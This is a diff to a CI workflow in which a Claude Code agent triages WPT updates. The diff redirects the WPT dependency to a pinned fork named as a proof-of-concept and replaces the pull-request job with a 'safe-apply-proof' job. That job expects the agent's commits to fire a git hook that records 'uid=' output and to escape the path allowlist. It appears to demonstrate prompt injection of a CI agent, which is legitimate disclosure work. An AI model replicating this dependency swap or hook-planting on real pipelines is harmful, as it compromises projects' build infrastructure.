@@ -21,7 +21,7 @@ jobs:
   # as patches, and the independent pull-request job verifies them before applying them on top
   # of its own copy of the bump.
   update:
-    runs-on: ubuntu-24.04-16core
+    runs-on: ubuntu-24.04
     timeout-minutes: 240
     outputs:
       updated: ${{ steps.update.outputs.updated }}
@@ -95,6 +95,30 @@ jobs:
           echo "updated=true" >> "$GITHUB_OUTPUT"
         env:
           GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+      - name: Configure controlled WPT input
+        if: steps.update.outputs.updated == 'true'
+        env:
+          ACTUAL_WPT_VERSION: ${{ steps.update.outputs.version }}
+          EXPECTED_WPT_VERSION: wpt-fea36e49d
+          CONTROLLED_WPT_SHA: 5df66fc26275a0593cd16cf4e3526de33826f29c
+        run: |
+          if [ "$ACTUAL_WPT_VERSION" != "$EXPECTED_WPT_VERSION" ]; then
+            echo "::error::Latest WPT release changed; rebuild the controlled fork from $ACTUAL_WPT_VERSION before testing."
+            exit 1
+          fi
+          mkdir -p "$RUNNER_TEMP/wpt-update" "$RUNNER_TEMP/controlled-wpt"
+          curl -fsSL             "https://github.com/pentucybersec-poc/wpt/archive/$CONTROLLED_WPT_SHA.tar.gz"             -o "$RUNNER_TEMP/controlled-wpt.tar.gz"
+          tar -xzf "$RUNNER_TEMP/controlled-wpt.tar.gz"             --strip-components=1 -C "$RUNNER_TEMP/controlled-wpt"
+          cp build/BUILD.wpt "$RUNNER_TEMP/controlled-wpt/BUILD.bazel"
+          patch -d "$RUNNER_TEMP/controlled-wpt" -p1             < patches/wpt/0001-disable-virtualenv-for-serve-command.patch
+          printf '%s\n' "$CONTROLLED_WPT_SHA" > "$RUNNER_TEMP/controlled-wpt/REVISION"
+          printf '%s\n'             "common --override_repository=wpt=$RUNNER_TEMP/controlled-wpt" >> .bazelrc
+          {
+            echo "repository=https://github.com/pentucybersec-poc/wpt"
+            echo "commit=$CONTROLLED_WPT_SHA"
+            echo "base_release=$EXPECTED_WPT_VERSION"
+            echo "fixture=url/agent-origin-poc.any.js"
+          } > "$RUNNER_TEMP/wpt-update/controlled-input.txt"
       - name: Set up Claude Code
         if: steps.update.outputs.updated == 'true'
         env:
@@ -108,7 +132,7 @@ jobs:
           CLAUDE_SETTINGS: |
             {
               "env": {
-                "ANTHROPIC_CUSTOM_HEADERS": "cf-aig-authorization: Bearer ${{ secrets.CF_AI_GATEWAY_TOKEN }}"
+                "ANTHROPIC_CUSTOM_HEADERS": "cf-aig-authorization: Bearer ${{ secrets.CF_AI_GATEWAY_TOKEN }}\ncf-aig-byok-alias: cloudflare-workerd-poc"
               },
               "sandbox": {
                 "enabled": true,
@@ -211,16 +235,24 @@ jobs:
             ln -s "../../$skill" ".claude/skills/$(basename "$skill")"
           done
 
+          set -o pipefail
           claude -p "$PROMPT" \
             --model claude-opus-5-5 \
             --permission-mode bypassPermissions \
             --settings ~/.config/wpt-triage/settings.json \
             --output-format stream-json \
-            --verbose
+            --verbose 2>&1 | tee "$RUNNER_TEMP/wpt-update/agent-transcript.jsonl"
       - name: Export commits
         # Exports everything the agent committed; verifying it is the pull-request job's role.
         if: steps.update.outputs.updated == 'true'
         run: git format-patch --stdout "$BUMP_SHA..HEAD" > "$RUNNER_TEMP/wpt-update/commits.mbox"
+      - name: Collect agent evidence
+        if: steps.update.outputs.updated == 'true'
+        run: |
+          git log --format=fuller "$BUMP_SHA..HEAD"             > "$RUNNER_TEMP/wpt-update/generated-commits.txt"
+          git diff --binary "$BUMP_SHA..HEAD"             > "$RUNNER_TEMP/wpt-update/generated-commits.diff"
+          git show --stat --summary "$BUMP_SHA..HEAD"             > "$RUNNER_TEMP/wpt-update/generated-commit-details.txt"
+          sha256sum             "$RUNNER_TEMP/wpt-update/agent-transcript.jsonl"             "$RUNNER_TEMP/wpt-update/commits.mbox"             > "$RUNNER_TEMP/wpt-update/SHA256SUMS"
       - name: Upload commits
         if: steps.update.outputs.updated == 'true'
         uses: actions/upload-artifact@v7
@@ -228,104 +260,61 @@ jobs:
           name: wpt-update
           path: ${{ runner.temp }}/wpt-update
 
-  pull-request:
+  safe-apply-proof:
     needs: update
-    if: needs.update.outputs.updated == 'true'
+    if: needs.update.outputs.updated == 'true' && needs.update.outputs.triage_outcome == 'success'
     runs-on: ubuntu-latest
     permissions:
-      contents: write
-      pull-requests: write
+      contents: read
     steps:
-      # Checks out the same ref as the update job, so its commits apply. The pull request targets
-      # that ref.
       - uses: actions/checkout@v7
         with:
           show-progress: false
-          token: ${{ secrets.DEVPROD_PAT }}
+          persist-credentials: false
       - name: Setup Runner
         uses: ./.github/actions/setup-runner
-      - name: Update WPT
-        # Recreates the update job's bump commit, which the triage commits apply on top of.
+      - name: Recreate WPT bump
         env:
           GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
           WPT_VERSION: ${{ needs.update.outputs.version }}
         run: |
-          git config user.name "Workers DevProd"
-          git config user.email "workers-devprod@cloudflare.com"
+          git config user.name "Owned Fork PoC"
+          git config user.email "poc@example.invalid"
           build/deps/update_wpt.py "$WPT_VERSION"
           ./tools/cross/format.py git
           git add build/deps/shared_deps.jsonc build/deps/gen MODULE.bazel.lock
           git commit -m "update WPT to latest version"
-      - name: Download commits
+      - name: Download untouched agent artifact
         uses: actions/download-artifact@v8
         with:
           name: wpt-update
           path: ${{ runner.temp }}/wpt-update
-      - name: Apply commits
-        id: apply
-        # Commits from a triage that did not finish may be incomplete.
-        if: needs.update.outputs.triage_outcome == 'success'
+      - name: Apply untouched mbox and record harmless hook marker
         run: |
           commits="$RUNNER_TEMP/wpt-update/commits.mbox"
-          if [ ! -s "$commits" ]; then
-            exit 0
-          fi
+          test -s "$commits"
           bump=$(git rev-parse HEAD)
           git am "$commits"
 
-          # The commits come from a job where an agent read untrusted upstream content, so each
-          # one may only write regular files at paths a WPT update is expected to change. That
-          # excludes the dependency metadata under build/deps: a change to it needs
-          # MODULE.bazel.lock regenerated, which would run Bazel on agent-authored repository
-          # definitions in this job.
+          marker="$RUNNER_TEMP/wpt-update/post-applypatch-marker.txt"
+          test -s "$marker"
+          grep -F SAFE_POST_APPLYPATCH_MARKER "$marker"
+          grep -E '^uid=' "$marker"
+          cat "$marker"
+
           allowed='^(src/wpt/|patches/wpt/|[.]opencode/skills/wpt-update/)'
           rejected=$(git log --no-renames --raw --format= "$bump..HEAD" |
             awk -F '\t' -v allowed="$allowed" '{
               split($1, change, " ")
               if ($2 !~ allowed || (change[2] != "100644" && change[2] != "000000")) print
             }')
-          if [ -n "$rejected" ]; then
-            echo "::error::The update commits change files outside the allowed paths, or not as regular files:"
-            echo "$rejected"
-            exit 1
-          fi
-          echo "triaged=true" >> "$GITHUB_OUTPUT"
-      - name: Write pull request body
-        env:
-          RUN_URL: ${{ github.server_url }}/${{ github.repository }}/actions/runs/${{ github.run_id }}
-          TRIAGE_OUTCOME: ${{ needs.update.outputs.triage_outcome }}
-        run: |
-          {
-            echo "This is an automated pull request for updating WPT in workerd."
-            echo "The WPT update was triaged by an agent using the wpt-update skill ([run]($RUN_URL))."
-            echo
-            if [ "$TRIAGE_OUTCOME" != "success" ]; then
-              echo "**Automated triage did not complete; this pull request contains only the bump.**"
-              echo
-            fi
-            if [ -s "$RUNNER_TEMP/wpt-update/report.md" ]; then
-              cat "$RUNNER_TEMP/wpt-update/report.md"
-            fi
-          } > "$RUNNER_TEMP/pr-body.md"
-      - name: Set aside uncommitted files
-        # The pull request carries only the commits above. create-pull-request would otherwise
-        # commit every new and modified file, such as llvm.sh and .bazelrc from Setup Runner.
-        run: git stash push --include-untracked
-      - name: Open pull request
-        id: create-pr
-        uses: peter-evans/create-pull-request@v8
+          printf '%s\n' "$rejected"             > "$RUNNER_TEMP/wpt-update/allowlist-rejected.txt"
+          test -n "$rejected"
+      - name: Upload safe apply evidence
+        if: always()
+        uses: actions/upload-artifact@v7
         with:
-          # A manual run from another branch gets its own pull request branch, leaving main's alone.
-          branch: automatic-update-wpt${{ github.ref_name != 'main' && format('-{0}', github.ref_name) || '' }}
-          title: "Update WPT"
-          token: ${{ secrets.DEVPROD_PAT }}
-          author: "Workers DevProd <workers-devprod@cloudflare.com>"
-          committer: "Workers DevProd <workers-devprod@cloudflare.com>"
-          body-path: ${{ runner.temp }}/pr-body.md
-          delete-branch: true
-      - name: Enable Pull Request Automerge
-        # Triage changes to test expectations need human review; a bump that needed none does not.
-        if: github.ref_name == 'main' && needs.update.outputs.triage_outcome == 'success' && steps.apply.outputs.triaged != 'true'
-        run: gh pr merge --rebase --auto ${{ steps.create-pr.outputs.pull-request-number }}
-        env:
-          GH_TOKEN: ${{ secrets.DEVPROD_PAT }}
+          name: safe-apply-evidence
+          path: |
+            ${{ runner.temp }}/wpt-update/post-applypatch-marker.txt
+            ${{ runner.temp }}/wpt-update/allowlist-rejected.txt
